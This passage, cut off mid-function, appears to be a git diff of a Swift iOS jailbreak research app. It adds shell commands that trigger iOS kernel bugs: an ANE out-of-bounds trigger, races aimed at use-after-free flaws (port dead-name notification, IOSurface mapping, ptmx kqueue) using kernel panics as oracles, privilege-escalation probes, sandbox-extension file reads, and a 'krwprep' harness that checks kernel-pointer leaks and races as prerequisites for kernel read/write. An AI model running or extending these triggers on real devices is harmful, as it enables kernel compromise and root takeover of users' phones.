@@ -37,6 +37,65 @@ import Network
 import VideoToolbox
 import CoreMedia
 
+// Minimal NSXPC surface for the iOS 24A446 clocksyncd export.  This is kept
+// deliberately small: the generic xpcsend command can reach the Mach service,
+// but it cannot encode an NSXPC method invocation.  The first probe is the
+// daemon's non-mutating availability query; later methods are added only after
+// the interface and reply shape are observed on-device.
+@objc(TSXDaemonServiceServerProtocol)
+private protocol TimeSyncProbeProtocol: NSObjectProtocol {
+    @objc(openXPCConnection)
+    func openXPCConnection()
+    @objc(openDaemonClientWithRegistryEntryID:clientType:reply:)
+    func openDaemonClientWithRegistryEntryID(_ registryEntryID: UInt64,
+                                             clientType: UInt32,
+                                             reply: @escaping (NSNumber?, NSError?) -> Void)
+    @objc(closeDaemonClient:reply:)
+    func closeDaemonClient(_ client: UInt32, reply: @escaping (NSError?) -> Void)
+    @objc(callMethodForDaemonClient:clientMethodSelector:scalarInputs:structInput:scalarOutputCount:reply:)
+    func callMethodForDaemonClient(_ client: UInt32,
+                                   clientMethodSelector: UInt32,
+                                   scalarInputs: NSData?,
+                                   structInput: NSData?,
+                                   scalarOutputCount: UInt32,
+                                   reply: @escaping (NSNumber?, NSData?, NSError?) -> Void)
+    @objc(propertyForRegistryEntryID:signpostID:key:reply:)
+    func propertyForRegistryEntryID(_ registryEntryID: UInt64,
+                                    signpostID: UInt64,
+                                    key: Any?,
+                                    reply: @escaping (Any?, NSError?) -> Void)
+    @objc(propertiesForRegistryEntryID:signpostID:reply:)
+    func propertiesForRegistryEntryID(_ registryEntryID: UInt64,
+                                      signpostID: UInt64,
+                                      reply: @escaping (Any?, NSError?) -> Void)
+    @objc(isMSGServiceAvailable:)
+    func isMSGServiceAvailable(_ reply: @escaping (Bool) -> Void)
+    @objc(startMSGExternalSync:reply:)
+    func startMSGExternalSync(_ value: Any?, reply: @escaping (NSError?) -> Void)
+    @objc(stopMSGExternalSync:reply:)
+    func stopMSGExternalSync(_ value: UInt32, reply: @escaping (NSError?) -> Void)
+    @objc(getMSGClockInfo:reply:)
+    func getMSGClockInfo(_ value: Any?, reply: @escaping (Any?, NSError?) -> Void)
+    @objc(addMSGClock:withNominalSyncDuration:reply:)
+    func addMSGClock(_ value: Any?, withNominalSyncDuration duration: Any?, reply: @escaping (NSError?) -> Void)
+    @objc(addMSGClockRef:reply:)
+    func addMSGClockRef(_ value: Any?, reply: @escaping (NSError?) -> Void)
+    @objc(removeMSGClock:reply:)
+    func removeMSGClock(_ value: Any?, reply: @escaping (NSError?) -> Void)
+    @objc(restoreMSGClockSession:nominalSyncDuration:refCnt:reply:)
+    func restoreMSGClockSession(_ value: Any?, nominalSyncDuration duration: Any?, refCnt: UInt64, reply: @escaping (NSError?) -> Void)
+    @objc(getSyncEntityManagerWithReply:)
+    func getSyncEntityManagerWithReply(_ reply: @escaping (Any?, NSError?) -> Void)
+    @objc(getActiveFollowSessionUUIDs:)
+    func getActiveFollowSessionUUIDs(_ reply: @escaping (Any?) -> Void)
+    @objc(startFollowSyncSessionWithConfig:delegate:reply:)
+    func startFollowSyncSessionWithConfig(_ config: Any?, delegate: Any?, reply: @escaping (NSError?) -> Void)
+    @objc(stopFollowSyncSession:reply:)
+    func stopFollowSyncSession(_ value: Any?, reply: @escaping (NSError?) -> Void)
+    @objc(getFollowStatusForSession:reply:)
+    func getFollowStatusForSession(_ value: Any?, reply: @escaping (Any?, NSError?) -> Void)
+}
+
 // MARK: - SSH constants (RFC 4253 / 4254 / RFC 8731)
 
 private enum SSH {
@@ -86,6 +145,42 @@ private enum SSH {
     static let version = "SSH-2.0-SPBY_1.0"
 
     static let maxPacketLength = 32768     // safety cap for parsed packets
+
+    /// Human name for a transport message id, so logs read "CHANNEL_OPEN" not "90".
+    static func name(_ id: Int) -> String {
+        switch id {
+        case disconnect:                 return "DISCONNECT"
+        case ignore:                     return "IGNORE"
+        case unimplemented:              return "UNIMPLEMENTED"
+        case debugMsg:                   return "DEBUG"
+        case serviceRequest:             return "SERVICE_REQUEST"
+        case serviceAccept:              return "SERVICE_ACCEPT"
+        case extInfo:                    return "EXT_INFO"
+        case kexInit:                    return "KEXINIT"
+        case newKeys:                    return "NEWKEYS"
+        case kexdhInit:                  return "KEX_ECDH_INIT"
+        case kexdhReply:                 return "KEX_ECDH_REPLY"
+        case userauthRequest:            return "USERAUTH_REQUEST"
+        case userauthFailure:            return "USERAUTH_FAILURE"
+        case userauthSuccess:            return "USERAUTH_SUCCESS"
+        case userauthBanner:             return "USERAUTH_BANNER"
+        case globalRequest:              return "GLOBAL_REQUEST"
+        case requestSuccess:             return "REQUEST_SUCCESS"
+        case requestFailure:             return "REQUEST_FAILURE"
+        case channelOpen:                return "CHANNEL_OPEN"
+        case channelOpenConfirmation:    return "CHANNEL_OPEN_CONFIRMATION"
+        case channelOpenFailure:         return "CHANNEL_OPEN_FAILURE"
+        case channelWindowAdjust:        return "CHANNEL_WINDOW_ADJUST"
+        case channelData:                return "CHANNEL_DATA"
+        case channelExtendedData:        return "CHANNEL_EXTENDED_DATA"
+        case channelEof:                 return "CHANNEL_EOF"
+        case channelClose:               return "CHANNEL_CLOSE"
+        case channelRequest:             return "CHANNEL_REQUEST"
+        case channelSuccess:             return "CHANNEL_SUCCESS"
+        case channelFailure:             return "CHANNEL_FAILURE"
+        default:                         return "MSG_\(id)"
+        }
+    }
 }
 
 // MARK: - Wire encoding helpers (RFC 4251)
@@ -330,9 +425,9 @@ private func c_proc_listallpids(_ buffer: UnsafeMutablePointer<pid_t>?,
                                 _ size: Int32) -> Int32
 
 @_silgen_name("proc_pidinfo")
-private func c_proc_pidinfo(_ pid: pid_t, _ flavor: Int32, _ arg: UInt64,
-                            _ buffer: UnsafeMutableRawPointer,
-                            _ size: Int32) -> Int32
+func c_proc_pidinfo(_ pid: pid_t, _ flavor: Int32, _ arg: UInt64,
+                    _ buffer: UnsafeMutableRawPointer,
+                    _ size: Int32) -> Int32
 
 private let PROC_PIDT_SHORTBSDINFO: Int32 = 13
 
@@ -381,6 +476,9 @@ final class BuiltinShell: ShellLike {
           helper start|status
                             start SPTM agent listener on :5350 (for sptm_jb.py)
           id | whoami       real uid/gid of the app process
+          krwprep [sandbox|leak|race|status]
+                            kread/kwrite readiness gates: sandbox identity,
+                            decmpfs leak stability, and bounded race oracles
           uid0              honest setuid(0) probe + what root requires
           tryroot           off-book privesc probes (syscalls, mach, paths)
           uname [-a]        kernel identification
@@ -420,15 +518,26 @@ final class BuiltinShell: ShellLike {
           surfhunt          pinned IOKit battery (CLCD + scaler + ANE + IOSurface)
           clcdfuzz          IMF table shapes on AppleCLCD2
           scalerfuzz        M2 scaler legacy 12-selector pins
-          anefuzz           exact-size ANE selectors 0..10 (H1xANELoadBalancer)
-          anemap [SVC] [T]   structure-aware ANE sweep; T forces the open type
-          anetype [SVC] [T]  open ANE type T (default 4), probe both dispatch tables
+          scalerprops       M2 scaler non-null IOSurfaceAccelerator property matrix
+           anefuzz           exact-size ANE selectors 0..10 (H1xANELoadBalancer)
+           anemap [SVC] [T]   structure-aware ANE sweep; T forces the open type
+           anemapio [N]       IOConnectMapMemory64 types 0..N; add state for B5/B6 lifecycle receipt
+           anetype [SVC] [T]  open ANE type T (default 4), probe both dispatch tables
           aneasync [SVC] [SEL] [T] [VAL]  async ANE_ProgramSendRequest (sel 2); add "sweep"
           anecall [SVC] [SEL] [T] [SC0] [FILL]  shape-aware sync call; add "sweep"
           anecseq svc=NAME type=N sc0=HEX fill=HEX SEL...  many selectors, ONE client
           aneprog svc=NAME sel=N type=T st=HEX si=N so=N sos=HEX sc=.. ref=.. set=off:v:W,..  raw async B2 driver
           anepdesc svc=NAME sel=N type=T dlen=HEX plen=HEX fill=HEX d=off:v:W,.. p=off:v:W,.. sc=.. so=N sos=HEX
                             user-VA descriptor driver: maps 0xd88/0xe8 blobs from this process and calls A2
+          aneoob [type=T] [lc=N] [fill=HEX] [d=off:v:W,..] [p=off:v:W,..]
+                            ANE PIBMI OOB trigger: DoProgramCreate (A-sel2) then B5/PIBMI (B-sel5) on ONE conn
+                            lc = inner loop count sent to B5 input[+0x810] (default 0x20, range [1,0x80])
+                            gate: input[+0x810] < 0x81 passes; scalar[0]=0 bypasses B5 error check
+          fuzzscan [SECONDS] [max=N] [SERVICE...]
+                            bounded declared-shape IOKit output KPTR scan
+          fuzzcoverage [SECONDS] [max=N] [SERVICE...]
+                            same matrix with per-service/selector shape,
+                            error, and observed output-size coverage
           imffuzz           exact-size IMF selectors 0..35 (IOMobileFramebuffer)
           imfbringup        IMF setup (sel 4/7/8/18/25/17) then probe 15/20
           imfrace [N]       IMF sel15/20 race loop (after bring-up on each conn)
@@ -484,6 +593,30 @@ final class BuiltinShell: ShellLike {
                             Default 30 4. The oracle is a kernel panic
                             (A/24A446 PC in 0xa214000-0xa216000; B/24B119 brk at
                             desc 0xc7bddc/0xc7bdc8), not a userspace kr.
+          dnnotify [SECONDS] [THREADS]
+                            CVE-2026-84495 H1 lifetime probe: destroy receive
+                            ports with DEAD_NAME/SEND_POSSIBLE/NO_SENDERS still
+                            registered so ipc_port_dnnotify walks a live request
+                            table while other threads cancel/realloc its slots.
+                            Default 30 4. Oracle: panic PC static
+                            0xa215e24-0xa215f18 (24A446).
+          iokmap [SECONDS] [THREADS]
+                            CVE-2026-84495 H2 lifetime probe: race
+                            IOConnectMapMemory64/UnmapMemory64 on IOSurfaceRoot
+                            against IOServiceClose (IOSKMapper::free) from a
+                            shared connection pool. Default 30 4. Oracle: panic
+                            PC static 0xaa064c4-0xaa065fc (24A446).
+          ptmxrace [SECONDS] [THREADS] [MODE]
+                            ptmx knote-hook lifetime probe (112474-class UAF,
+                            app-reachable via /dev/ptmx + kqueue). On 24A446 the
+                            knote hook is read as a `struct ptmx_ioctl *` that
+                            ptmx_free_ioctl() frees on the last close, while a
+                            concurrent kevent(kq, NULL, 0, ..) scan can still be
+                            inside ptmx_kqops_process. Owners attach EVFILT_READ/
+                            WRITE then close slave-then-master; scanners spin
+                            f_process over the published kqueue. Default 30 4
+                            close. Oracle: panic PC static
+                            0xa7a38a0-0xa7a3f10 (24A446 ptmx kqops cluster).
           portcount           Report IPC entry table size (iis_table_size / in_use)
                             so ipc1race burst can be sized to exceed capacity.
           dupertest           IOHID + DOVI RPU + duper-cves crosswalk smoke
@@ -518,13 +651,15 @@ final class BuiltinShell: ShellLike {
                             every return code to the zeroed-content baseline, and
                             journals each iteration (cfuzz_journal.log) for crash
                             bisection. Reports drift vs baseline.
-          f1test [agx]      repro the IOSurface compressed-plane 32-bit wrap:
+          f1test [agx|geom]
+                            repro the IOSurface compressed-plane 32-bit wrap:
                             create with raw sel0 XML (on one kept-open
                             connection) + public IOSurfaceCreate (wrap vs
                             no-wrap control); `agx` then builds an
                             AGXAcceleratorG14P sel8 type-0x82 resource for both
                             a live wrap surface and a plain control surface,
-                            and reports the GPU VA/span.
+                            and reports the GPU VA/span; `geom` sweeps the
+                            primary w*h*bpe truncation with a 0x4000 alloc.
           sysctl NAME       read a sysctl value
           ksysfuzz start [MODE] [MAXN] [ITERS] [SEEDHEX]
                             on-device kernel-entry-surface fuzz campaign:
@@ -590,6 +725,7 @@ final class BuiltinShell: ShellLike {
                             own open(), must be EPERM) first, then the handshake,
                             then boundary probes.
           xpcsend SVC [K=V...]
+          sbxread TOKEN PATH  consume a sandbox extension, then read PATH
                             send one XPC dictionary to mach service SVC and
                             classify the reply (invalid/timeout/dictionary/error).
                             The delivery half of the root-surface audit: a
@@ -704,9 +840,12 @@ final class BuiltinShell: ShellLike {
         case "help": out = Self.helpText + "\n"
         case "helper": out = cmdHelper(args: Array(parts.dropFirst()))
         case "id": out = cmdID()
+        case "krwprep": out = cmdKRWPrep(args: Array(parts.dropFirst()))
         case "whoami": out = pwName(getuid()) + "\n"
+        case "spawnprobe": out = cmdSpawnProbe(args: Array(parts.dropFirst()))
+        case "taskinfoprobe": out = cmdTaskInfoProbe(args: Array(parts.dropFirst()))
         case "uid0": out = cmdUID0()
-        case "tryroot": out = cmdTryRoot()
+        case "tryroot": out = cmdTryRoot(args: Array(parts.dropFirst()))
         case "uname": out = cmdUname(args: Array(parts.dropFirst()))
         case "pwd": out = cwd + "\n"
         case "cd":
@@ -732,14 +871,18 @@ final class BuiltinShell: ShellLike {
         case "ave": out = cmdAVE(args: Array(parts.dropFirst()))
         case "jpeg": out = cmdJPEG(args: Array(parts.dropFirst()))
         case "ioscall": out = cmdIOSCall(args: Array(parts.dropFirst()))
+        case "iosscan": out = cmdIOSScan(args: Array(parts.dropFirst()))
+        case "iosnotify": out = cmdIOSNotify(args: Array(parts.dropFirst()))
         case "iospin": out = cmdIOSPin(args: Array(parts.dropFirst()))
         case "ioscensus": out = cmdIOSCensus(args: Array(parts.dropFirst()))
+        case "ios17observe": out = cmdIOS17Observe(args: Array(parts.dropFirst()))
         case "iosclirace": out = cmdIOSCliRace(args: Array(parts.dropFirst()))
         case "iosrace": out = cmdIOSRace(args: Array(parts.dropFirst()))
         case "metalfuzz": out = cmdMetalFuzz(args: Array(parts.dropFirst()))
         case "metalblit": out = cmdMetalBlit(args: Array(parts.dropFirst()))
         case "agxfuzz": out = cmdAGXFuzz(args: Array(parts.dropFirst()))
         case "svclookup": out = cmdSvcLookup(args: Array(parts.dropFirst()))
+        case "tsync": out = cmdTimeSync(args: Array(parts.dropFirst()))
         case "amfid":
             let rest = Array(parts.dropFirst())
             if rest.first == "fuzz" {
@@ -756,6 +899,7 @@ final class BuiltinShell: ShellLike {
         case "dyld": out = cmdDyld(args: Array(parts.dropFirst()))
         case "fdleak": out = cmdFdLeak(args: Array(parts.dropFirst()))
         case "xpcsend": out = cmdXPCSend(args: Array(parts.dropFirst()))
+        case "sbxread": out = cmdSandboxRead(args: Array(parts.dropFirst()))
         case "decmpfs": out = cmdDecmpfs(args: Array(parts.dropFirst()))
         case "appendfile": out = cmdAppendFile(args: Array(parts.dropFirst()))
         case "cmop": out = cmdCMOp(args: Array(parts.dropFirst()))
@@ -768,6 +912,7 @@ final class BuiltinShell: ShellLike {
         case "peekmem": out = cmdPeekMem(args: Array(parts.dropFirst()))
         case "cgbias": out = cmdCGBias(args: Array(parts.dropFirst()))
         case "shading": out = cmdShading(args: Array(parts.dropFirst()))
+        case "112611": out = cmdShading112611()
         case "docdir": out = cmdDocDir(Array(parts.dropFirst()))
         case "pdfdraw": out = cmdPDFDraw(args: Array(parts.dropFirst()))
         case "pdfpreview": out = cmdPDFPreview(args: Array(parts.dropFirst()))
@@ -796,6 +941,7 @@ final class BuiltinShell: ShellLike {
                 .joined(separator: "\n") + "\n"
         case "anefuzz": out = cmdANEFuzz(args: Array(parts.dropFirst()))
         case "anemap": out = cmdANEMap(args: Array(parts.dropFirst()))
+        case "anemapio": out = cmdANEMapIO(args: Array(parts.dropFirst()))
         case "iomap": out = cmdIOMap(args: Array(parts.dropFirst()))
         case "anetype": out = cmdANEType(args: Array(parts.dropFirst()))
         case "aneasync": out = cmdANEAync(args: Array(parts.dropFirst()))
@@ -804,21 +950,29 @@ final class BuiltinShell: ShellLike {
         case "aneprobe": out = cmdANEProbe(args: Array(parts.dropFirst()))
         case "aneprog": out = cmdANEProg(args: Array(parts.dropFirst()))
         case "anepdesc": out = cmdANEPDesc(args: Array(parts.dropFirst()))
+        case "aneoob": out = cmdANEOOB(args: Array(parts.dropFirst()))
         case "surfhunt": out = cmdSurfHunt(args: Array(parts.dropFirst()))
         case "clcdfuzz": out = cmdCLCDFuzz(args: Array(parts.dropFirst()))
         case "scalerfuzz": out = cmdScalerFuzz(args: Array(parts.dropFirst()))
+        case "scalerprops": out = cmdScalerProps(args: Array(parts.dropFirst()))
+        case "scalertear": out = cmdScalerTear(args: Array(parts.dropFirst()))
         case "imffuzz": out = cmdIMFFuzz(args: Array(parts.dropFirst()))
         case "imfbringup": out = cmdIMFBringup(args: Array(parts.dropFirst()))
         case "imfrace": out = cmdIMFRace(args: Array(parts.dropFirst()))
         case "imfrace5": out = cmdIMFRace5(args: Array(parts.dropFirst()))
         case "imfrace5b": out = cmdIMFRace5b(args: Array(parts.dropFirst()))
         case "fuzzsvc": out = cmdFuzzSvc(args: Array(parts.dropFirst()))
+        case "fuzzscan": out = cmdFuzzScan(args: Array(parts.dropFirst()))
+        case "fuzzcoverage": out = cmdFuzzCoverage(args: Array(parts.dropFirst()))
         case "cfuzz": out = cmdContentFuzz(args: Array(parts.dropFirst()))
         case "svcscan": out = cmdSvcScan(args: Array(parts.dropFirst()))
+        case "aveuc": out = cmdAVEUserClientProbe()
         case "selsweep": out = cmdSelSweep(args: Array(parts.dropFirst()))
         case "jrace": out = cmdJRace(args: Array(parts.dropFirst()))
         case "bgrace": out = cmdBGRace(args: Array(parts.dropFirst()))
         case "madvprobe": out = cmdMadvProbe(args: Array(parts.dropFirst()))
+        case "clcd2": out = cmdCLCD2(args: Array(parts.dropFirst()))
+        case "anelb": out = cmdANELB(args: Array(parts.dropFirst()))
         case "gcprobe": out = cmdGCProbe(args: Array(parts.dropFirst()))
         case "avcfuzz": out = cmdAVCFuzz(args: Array(parts.dropFirst()))
         case "necpfuzz":
@@ -848,7 +1002,48 @@ final class BuiltinShell: ShellLike {
             let ia = Array(parts.dropFirst())
             let secs = ia.count > 0 ? (Int(ia[0]) ?? 30) : 30
             let th = ia.count > 1 ? (Int(ia[1]) ?? 4) : 4
-            out = IpcRace1.run(seconds: secs, threads: th).joined(separator: "\n") + "\n"
+            let mode = ia.count > 2 ? ia[2] : "grow"
+            out = IpcRace1.run(seconds: secs, threads: th, mode: mode)
+                .joined(separator: "\n") + "\n"
+        case "dnnotify":
+            let ia = Array(parts.dropFirst())
+            let secs = ia.count > 0 ? (Int(ia[0]) ?? 30) : 30
+            let th = ia.count > 1 ? (Int(ia[1]) ?? 4) : 4
+            let mode = ia.count > 2 ? ia[2] : "ring"
+            out = DnnotifyRace.run(seconds: secs, threads: th, mode: mode)
+                .joined(separator: "\n") + "\n"
+        case "ptmxrace":
+            let ia = Array(parts.dropFirst())
+            let secs = ia.count > 0 ? (Int(ia[0]) ?? 30) : 30
+            let th = ia.count > 1 ? (Int(ia[1]) ?? 4) : 4
+            let mode = ia.count > 2 ? ia[2] : "close"
+            out = PtmxKqueueRace.run(seconds: secs, threads: th, mode: mode)
+                .joined(separator: "\n") + "\n"
+        case "wdqrace":
+            let ia = Array(parts.dropFirst())
+            let secs = ia.count > 0 ? (Int(ia[0]) ?? 30) : 30
+            let th = ia.count > 1 ? (Int(ia[1]) ?? 6) : 6
+            let sp = ia.count > 2 ? (Int(ia[2]) ?? 2) : 2
+            out = WqPtrRace.run(seconds: secs, threads: th, spawners: sp)
+                .joined(separator: "\n") + "\n"
+        case "wdqscan":
+            let ia = Array(parts.dropFirst())
+            let n = ia.count > 0 ? (Int(ia[0]) ?? 512) : 512
+            out = WqPtrRace.scan(count: n).joined(separator: "\n") + "\n"
+        case "mcjoin":
+            out = McastRace.reach().joined(separator: "\n") + "\n"
+        case "mcrace":
+            let ia = Array(parts.dropFirst())
+            let secs = ia.count > 0 ? (Int(ia[0]) ?? 30) : 30
+            let th = ia.count > 1 ? (Int(ia[1]) ?? 4) : 4
+            let mode = ia.count > 2 ? ia[2] : "mix"
+            out = McastRace.run(seconds: secs, threads: th, mode: mode)
+                .joined(separator: "\n") + "\n"
+        case "iokmap":
+            let ia = Array(parts.dropFirst())
+            let secs = ia.count > 0 ? (Int(ia[0]) ?? 30) : 30
+            let th = ia.count > 1 ? (Int(ia[1]) ?? 4) : 4
+            out = IokMapperProbe.run(seconds: secs, threads: th).joined(separator: "\n") + "\n"
         case "portcount":
             // Report actual IPC entry table size via mach_port_space_basic_info
             // so ipc1race's burst can be sized to exceed the table capacity.
@@ -880,6 +1075,7 @@ final class BuiltinShell: ShellLike {
         case "selftest": out = cmdSelfTest()
         case "sysctl": out = cmdSysctl(args: Array(parts.dropFirst()))
         case "ksysfuzz": out = cmdKSysFuzz(args: Array(parts.dropFirst()))
+        case "csymfuzz": out = cmdCSymFuzz(args: Array(parts.dropFirst()))
         case "env":
             out = ProcessInfo.processInfo.environment
                 .map { "\($0.key)=\($0.value)" }.sorted().joined(separator: "\n") + "\n"
@@ -920,6 +1116,259 @@ final class BuiltinShell: ShellLike {
         return s
     }
 
+    /// krwprep — assemble the three prerequisites for a future, independently
+    /// verified kernel-memory backend. This command is intentionally a
+    /// readiness harness, not a privilege-escalation primitive:
+    ///
+    ///   sandbox  records the actual app identity and denied/allowed paths;
+    ///   leak     replays the existing decmpfs readback and requires a stable
+    ///            kernel-shaped qword at one offset across every sample;
+    ///   race     runs an existing bounded race with an explicit crash oracle.
+    ///
+    /// No address supplied by a caller is dereferenced, and no credential or
+    /// kernel pointer is modified. A later kread/kwrite implementation must
+    /// provide its own target proof and pass the gates below before it can be
+    /// wired into stage C.
+    private func cmdKRWPrep(args: [String]) -> String {
+        let stage = (args.first ?? "status").lowercased()
+        var lines: [String] = [
+            "krwprep — kernel-memory readiness (diagnostic only)",
+            "  target proof: CLOSED until a controlled address change is observed",
+            "  kread backend: NONE",
+            "  kwrite backend: NONE"
+        ]
+
+        func sandboxStage() {
+            let uid = getuid()
+            let euid = geteuid()
+            let gid = getgid()
+            lines.append("sandbox: uid=\(uid) euid=\(euid) gid=\(gid)")
+            lines.append("sandbox: app container=\(NSHomeDirectory())")
+            lines.append("sandbox: entitlements:")
+            lines.append(contentsOf: cmdEntitlements().split(separator: "\n").map(String.init)
+                .map { "  \($0)" })
+
+            let own = FileManager.default.urls(for: .documentDirectory,
+                                               in: .userDomainMask)[0]
+            let probe = own.appendingPathComponent("krwprep_sandbox_probe")
+            do {
+                try Data([0x53, 0x50, 0x42, 0x59]).write(to: probe,
+                                                         options: .atomic)
+                let ok = (try? Data(contentsOf: probe))?.count == 4
+                try? FileManager.default.removeItem(at: probe)
+                lines.append("sandbox: own Documents read/write=\(ok ? "ok" : "failed")")
+            } catch {
+                lines.append("sandbox: own Documents read/write=failed (\(error))")
+            }
+
+            for path in ["/var/root", "/private/var/root", "/System/Library"] {
+                let fd = open(path, O_RDONLY)
+                if fd >= 0 {
+                    close(fd)
+                    let label = path == "/System/Library" ? "public-read" : "opened (unexpected)"
+                    lines.append("sandbox: \(path)=\(label)")
+                } else {
+                    lines.append("sandbox: \(path)=denied errno=\(errno)")
+                }
+            }
+
+            let pageSize = 0x4000
+            let p = mmap(nil, pageSize, PROT_READ | PROT_WRITE,
+                         MAP_ANON | MAP_PRIVATE, -1, 0)
+            if let p, p != MAP_FAILED {
+                p.assumingMemoryBound(to: UInt8.self).initialize(repeating: 0x5a,
+                                                                  count: pageSize)
+                var outSize: vm_size_t = 0
+                let kr = vm_read_overwrite(mach_task_self_,
+                                           vm_address_t(UInt(bitPattern: p)),
+                                           vm_size_t(16),
+                                           vm_address_t(UInt(bitPattern: p)),
+                                           &outSize)
+                lines.append(String(format: "sandbox: self vm_read_overwrite kr=0x%x bytes=%u",
+                                    kr, outSize))
+                _ = munmap(p, pageSize)
+            } else {
+                lines.append("sandbox: anonymous mmap=failed errno=\(errno)")
+            }
+            lines.append("sandbox verdict: measurement only; no sandbox bypass")
+        }
+
+        func leakStage() {
+            let requested = args.dropFirst().first.flatMap { Int($0) } ?? 3
+            let runs = min(max(requested, 1), 8)
+            let log = DecmpfsSweep.Log()
+            let gate = DecmpfsSweep.stepZeroGate(log)
+            lines.append("leak: decmpfs xattr gate=\(gate ? "passed" : "failed")")
+            guard gate else {
+                lines.append("leak verdict: not attempted because the sandbox gate failed")
+                return
+            }
+            let docs = FileManager.default.urls(for: .documentDirectory,
+                                                in: .userDomainMask)[0]
+            let readDir = docs.appendingPathComponent("decmpfs_reads")
+            let prefix = "chunked-produce0-one_r"
+            // repeatSweep uses deterministic r1..rN names. Remove only this
+            // vector's old captures first so the gate is based exclusively on
+            // the samples produced by this invocation; otherwise a positive
+            // result could be inherited from a previous campaign.
+            let oldNames = (try? FileManager.default.contentsOfDirectory(atPath: readDir.path))?
+                .filter { $0.hasPrefix(prefix) && $0.hasSuffix(".bin") } ?? []
+            for name in oldNames {
+                try? FileManager.default.removeItem(at: readDir.appendingPathComponent(name))
+            }
+
+            lines.append(contentsOf: DecmpfsSweep.repeatSweep(
+                times: runs, only: ["chunked-produce0-one"]))
+
+            let names = (try? FileManager.default.contentsOfDirectory(atPath: readDir.path))?
+                .filter { $0.hasPrefix(prefix) && $0.hasSuffix(".bin") }
+                .sorted() ?? []
+            var byOffset: [Int: [UInt64]] = [:]
+            var kernelQwords = 0
+            func isKernelShaped(_ v: UInt64) -> Bool {
+                v >= 0xffff_0000_0000_0000
+            }
+            for name in names {
+                guard let data = try? Data(contentsOf: readDir.appendingPathComponent(name)) else {
+                    continue
+                }
+                if data.count < 8 { continue }
+                for off in stride(from: 0, through: data.count - 8, by: 8) {
+                    let value = data.withUnsafeBytes {
+                        $0.loadUnaligned(fromByteOffset: off, as: UInt64.self)
+                    }
+                    if isKernelShaped(value) { kernelQwords += 1 }
+                    byOffset[off, default: []].append(value)
+                }
+            }
+            var stable = 0
+            if names.count > 0 {
+                for values in byOffset.values where values.count == names.count {
+                    guard let first = values.first, first != 0,
+                          isKernelShaped(first), values.allSatisfy({ $0 == first }) else {
+                        continue
+                    }
+                    stable += 1
+                }
+            }
+            lines.append("leak samples=\(names.count) kernel-shaped-qwords=\(kernelQwords) " +
+                         "stable-same-offset=\(stable)")
+            if stable > 0 {
+                lines.append("leak verdict: candidate only; still no arbitrary kernel read")
+            } else {
+                lines.append("leak verdict: unstable/absent; kread gate remains CLOSED")
+            }
+        }
+
+        func raceStage() {
+            let mode = args.dropFirst().first?.lowercased() ?? "ipc"
+            if mode == "sptm" {
+                let iters = min(max(args.dropFirst(2).first.flatMap { Int($0) } ?? 2, 1), 8)
+                let rounds = min(max(args.dropFirst(3).first.flatMap { Int($0) } ?? 1, 1), 4)
+                let fireMode = args.dropFirst(4).first ?? "maphold"
+                lines.append(contentsOf: cmdRace(args: [String(iters), String(rounds), fireMode]
+                    + Array(args.dropFirst(5)))
+                    .split(separator: "\n").map(String.init))
+            } else if mode == "ipc1" || mode == "targeted" {
+                let seconds = min(max(args.dropFirst(2).first.flatMap { Int($0) } ?? 10, 2), 60)
+                let threads = min(max(args.dropFirst(3).first.flatMap { Int($0) } ?? 2, 2), 4)
+                lines.append("race mode: targeted ipc1 producer race (resource-heavy)")
+                lines.append(contentsOf: IpcRace1.run(seconds: seconds, threads: threads))
+            } else {
+                let seconds = min(max(args.dropFirst(2).first.flatMap { Int($0) } ?? 30, 2), 300)
+                let threads = min(max(args.dropFirst(3).first.flatMap { Int($0) } ?? 4, 2), 8)
+                let ops = min(max(seconds * 2000, 1000), 20000)
+                lines.append("race mode: bounded notification stress (use 'ipc1' for targeted producer race)")
+                lines.append(contentsOf: IpcPortProbe.run(ops: ops, threads: threads))
+            }
+            lines.append("race verdict: survival or KERN_SUCCESS is not kread/kwrite")
+        }
+
+        switch stage {
+        case "sandbox": sandboxStage()
+        case "leak": leakStage()
+        case "race": raceStage()
+        case "status":
+            sandboxStage()
+            lines.append("status: run 'krwprep leak 3' and 'krwprep race ipc 30 4' for bounded checks")
+        case "all":
+            sandboxStage()
+            leakStage()
+            raceStage()
+        default:
+            return "usage: krwprep [status|sandbox|leak [1..8]|race ipc [sec] [threads]|race ipc1 [sec] [threads]|race sptm [iters] [rounds] [mode]|all]\n"
+        }
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    /// Bounded posix_spawn lifecycle probe using this app's own signed image.
+    /// The child exits in JBAppApp.init before constructing any UI or helper
+    /// service; this exercises an app-bundle child rather than the sandbox-
+    /// denied /bin/sh path used by SSH exec requests.
+    private func cmdSpawnProbe(args: [String]) -> String {
+        let iterations = min(max(Int(args.first ?? "1") ?? 1, 1), 16)
+        guard let path = Bundle.main.executableURL?.path else {
+            return "spawnprobe: no app executable path\n"
+        }
+        var spawned = 0
+        var exited = 0
+        var spawnErrors: [Int32: Int] = [:]
+        var waitErrors: [Int32: Int] = [:]
+
+        for _ in 0..<iterations {
+            var pid: pid_t = 0
+            let rc: Int32 = path.withCString { cpath in
+                guard let argv0 = strdup(cpath),
+                      let argv1 = strdup("--spawn-child-exit") else {
+                    return ENOMEM
+                }
+                defer { free(argv0); free(argv1) }
+                var argv: [UnsafeMutablePointer<CChar>?] = [argv0, argv1, nil]
+                return argv.withUnsafeMutableBufferPointer { buf in
+                    posix_spawn(&pid, cpath, nil, nil, buf.baseAddress, environ)
+                }
+            }
+            guard rc == 0 else {
+                spawnErrors[rc, default: 0] += 1
+                continue
+            }
+            spawned += 1
+            var status: Int32 = 0
+            if waitpid(pid, &status, 0) == pid && status == 0 {
+                exited += 1
+            } else {
+                waitErrors[errno, default: 0] += 1
+            }
+        }
+        return "spawnprobe: image=app-bundle iterations=\(iterations) spawned=\(spawned) child_exit0=\(exited) spawnErrors=\(spawnErrors) waitErrors=\(waitErrors) uid=\(getuid())\n"
+    }
+
+    /// Exercise the exact proc_info -> PROC_PIDTASKINFO -> fill_taskprocinfo
+    /// path identified by the 24A446 call graph. Uses only this process's PID,
+    /// a correctly sized output buffer, and a bounded iteration count.
+    private func cmdTaskInfoProbe(args: [String]) -> String {
+        let iterations = min(max(Int(args.first ?? "1") ?? 1, 1), 4096)
+        let pid = getpid()
+        var buffer = [UInt64](repeating: 0, count: 12) // sizeof(proc_taskinfo)=96
+        let bytes = Int32(MemoryLayout<UInt64>.size * buffer.count)
+        var ok = 0
+        var short = 0
+        var errors: [Int32: Int] = [:]
+        for _ in 0..<iterations {
+            let result = buffer.withUnsafeMutableBytes { raw in
+                c_proc_pidinfo(pid, 4 /* PROC_PIDTASKINFO */, 0, raw.baseAddress!, bytes)
